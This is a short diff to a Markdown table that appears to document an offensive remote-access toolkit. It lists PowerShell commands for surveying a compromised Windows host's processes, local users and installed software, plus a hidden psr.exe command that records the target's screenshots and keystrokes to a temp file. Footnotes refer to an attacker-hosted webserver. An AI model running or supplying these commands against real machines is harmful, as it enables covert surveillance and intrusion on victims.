@@ -28,7 +28,7 @@
 |Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
 |Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
-|psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and<br />keystrokes for 4 seconds and save<br />the file to **`$Env:TMP\SHot.zip`**|
+|psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and<br />keystrokes for 4 seconds and save<br />to **`$Env:TMP\SHot.zip`**|
 
 **(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
 **(\*\*)** Requires files manual download from target host.<br />
